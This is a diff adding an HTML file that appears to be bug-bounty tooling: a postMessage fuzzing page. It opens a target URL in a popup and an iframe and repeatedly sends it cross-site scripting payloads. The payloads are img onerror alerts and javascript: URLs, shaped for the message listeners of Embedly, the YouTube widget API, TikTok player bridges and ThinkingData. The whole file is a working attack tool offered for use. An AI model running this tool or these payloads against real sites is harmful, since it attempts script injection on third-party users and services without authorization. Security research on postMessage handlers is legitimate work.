@@ -1,0 +1,57 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>postMessage battery v2 (hunt 35 / intent 11519)</title></head>
+<body>
+<h1>Attacker-origin postMessage battery v2</h1>
+<p>Usage: <code>?u=https%3A%2F%2Ftarget%2Fpath&mode=both|open|frame</code>. Opens the in-scope target in a
+new window (opener direction, works against X-Frame-Options SAMEORIGIN) and/or an iframe, then posts a
+battery of crafted messages from this foreign origin (window.location.origin) to it every 400 ms.</p>
+<pre id="log"></pre>
+<script>
+var L=document.getElementById('log');
+function log(s){L.textContent+=s+"\n";}
+var q=new URLSearchParams(location.search);
+var U=q.get('u'); var MODE=q.get('mode')||'both';
+if(!U){ log("no ?u= given"); } else {
+var X="<img src=x onerror=alert(document.domain)>";
+var payloads=[
+ // embedly platform.js top listener: JSON.parse(e.data) -> hub.notify("window.message", e, t)
+ JSON.stringify({method:"resize",height:"400",width:"400",sid:"zq",src:"https://cdn.embedly.com/widgets/media.html"}),
+ JSON.stringify({method:"resize",height:X,width:X,src:"https://cdn.embedly.com/widgets/media.html"}),
+ JSON.stringify({method:"card.load",html:X,src:"https://cdn.embedly.com/widgets/card.html",listener:"zq"}),
+ JSON.stringify({event:"card.load",listener:"zq",html:X,src:"https://cdn.embedly.com/widgets/card.html"}),
+ JSON.stringify({method:"modal.open",url:"javascript:alert(document.domain)",src:"https://cdn.embedly.com/widgets/modal.html"}),
+ JSON.stringify({method:"load",url:"javascript:alert(document.domain)",src:"https://cdn.embedly.com/widgets/media.html"}),
+ // YouTube www-widgetapi.js listener
+ JSON.stringify({event:"infoDelivery",id:0,channel:"widget",info:{videoData:{title:X},videoUrl:"javascript:alert(document.domain)"}}),
+ JSON.stringify({event:"initialDelivery",id:0,channel:"widget",info:{videoData:{title:X}}}),
+ JSON.stringify({event:"apiInfoDelivery",id:0,channel:"widget",info:{title:X}}),
+ // creators player bridges
+ JSON.stringify({eventType:"play"}), {cmd:"PonReady"},
+ {cmd:"PupdateMediaEvent",event:{type:"play",currentTime:1}},
+ {"x-tiktok-player":true,type:"onPlayerReady"},
+ // ThinkingData
+ "__ta_init_port__",
+ // generic shapes
+ {type:"html",html:X}, {type:"navigate",url:"javascript:alert(document.domain)"},
+ {action:"write",content:X}, {message:X}, {msg:X}, X,
+ JSON.stringify({type:"height",height:X}), JSON.stringify({type:"clipboardText",text:X}),
+ "requestToken","loginButtonClicked","200", "1"
+];
+var w=null, f=null;
+try{ if(MODE!=='frame'){ w=window.open(U,'zqtgt'); log("window.open attempted: "+(!!w)+" opener-of-child origin="+location.origin); } }catch(e){log("open err "+e);}
+if(MODE!=='open'){ try{ f=document.createElement('iframe'); f.name='zqfrm'; f.src=U; f.width=900; f.height=500; document.body.appendChild(f); log("iframe added"); }catch(e){log("frame err "+e);} }
+var i=0, sent=0;
+function tick(){
+  var p=payloads[i%payloads.length]; i++;
+  var t=[];
+  if(w) t.push(w);
+  if(f&&f.contentWindow) t.push(f.contentWindow);
+  t.forEach(function(c){ try{ c.postMessage(p,"*"); sent++; }catch(e){} });
+  if(i%payloads.length===0) log("round "+((i/payloads.length)|0)+" sent="+sent);
+  if(i<payloads.length*6) setTimeout(tick,400); else log("FINISHED sent="+sent);
+}
+setTimeout(tick,2000);
+}
+</script>
+</body></html>
